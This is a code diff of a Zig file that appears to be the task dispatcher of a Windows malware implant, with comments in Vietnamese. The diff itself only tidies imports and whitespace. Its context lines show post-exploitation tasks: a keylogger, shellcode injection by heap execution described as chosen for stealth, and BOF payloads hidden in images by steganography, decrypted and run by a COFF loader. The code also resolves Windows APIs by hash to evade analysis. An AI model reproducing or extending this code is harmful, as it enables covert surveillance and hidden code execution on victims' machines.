@@ -1,7 +1,7 @@
 const std = @import("std");
 const common = @import("../common.zig");
 const defs = @import("../definitions/definitions.zig");
-const resolver = @import("../api/resolver.zig");
+const resolver = @import("../resolver.zig");
 const processes = @import("processes.zig");
 const spy = @import("spy.zig");
 const injector = @import("injector.zig");
@@ -34,7 +34,7 @@ pub const TaskId = enum(u8) {
     // Post-Exploitation (0x40 - 0x4F)
     PEX_SCREENSHOT = 0x40,
     PEX_KEYLOG = 0x41,
-    
+
     _, // Catch-all cho các task chưa định nghĩa
 };
 
@@ -74,13 +74,13 @@ pub fn DispatchTask(allocator: std.mem.Allocator, packet: TaskPacket) void {
             if (packet.args.len > 0) {
                 duration = std.fmt.parseInt(u32, packet.args, 10) catch 30;
             }
-            
+
             spy.startKeylogger(allocator, duration) catch |err| {
                 dbg("Keylogger failed: {any}", .{err});
             };
         },
         .INJ_SHELLCODE => {
-            // Mặc định dùng Heap execution cho stealth, 
+            // Mặc định dùng Heap execution cho stealth,
             // hoặc chuyển sang Module Stomping nếu được yêu cầu (PoC mặc định dùng Heap)
             injector.executeViaHeap(packet.args);
         },
@@ -99,7 +99,7 @@ pub fn DispatchTask(allocator: std.mem.Allocator, packet: TaskPacket) void {
         },
         .INJ_BOF => {
             dbg("Processing BOF Payload...", .{});
-            
+
             // 1. Kiểm tra xem payload có ẩn trong ảnh (Steganography) không
             var bof_encrypted_data: []const u8 = packet.args;
             if (stegano.ExtractFromImage(packet.args)) |extracted| {
@@ -112,7 +112,7 @@ pub fn DispatchTask(allocator: std.mem.Allocator, packet: TaskPacket) void {
             // 2. Giải mã Time-based và kiểm tra Integrity
             if (crypto.decryptBofPayload(allocator, bof_encrypted_data)) |decrypted_bof| {
                 defer allocator.free(decrypted_bof);
-                
+
                 // 3. Nạp và thực thi BOF
                 coff_loader.LoadAndExecuteBOF(allocator, decrypted_bof) catch |err| {
                     dbg("Failed to load and execute BOF: {any}", .{err});
@@ -123,7 +123,7 @@ pub fn DispatchTask(allocator: std.mem.Allocator, packet: TaskPacket) void {
         },
         .SYS_DIE => {
             dbg("Termination command received. Unloading...", .{});
-            const pExitProcess: *const fn (u32) callconv(common.WINAPI) noreturn = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.additiveHash("ExitProcess")) orelse return);
+            const pExitProcess: defs.KERNEL32.EXIT_PROCESS = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.additiveHash("ExitProcess")) orelse return);
             pExitProcess(0);
         },
         .SYS_INFO => {
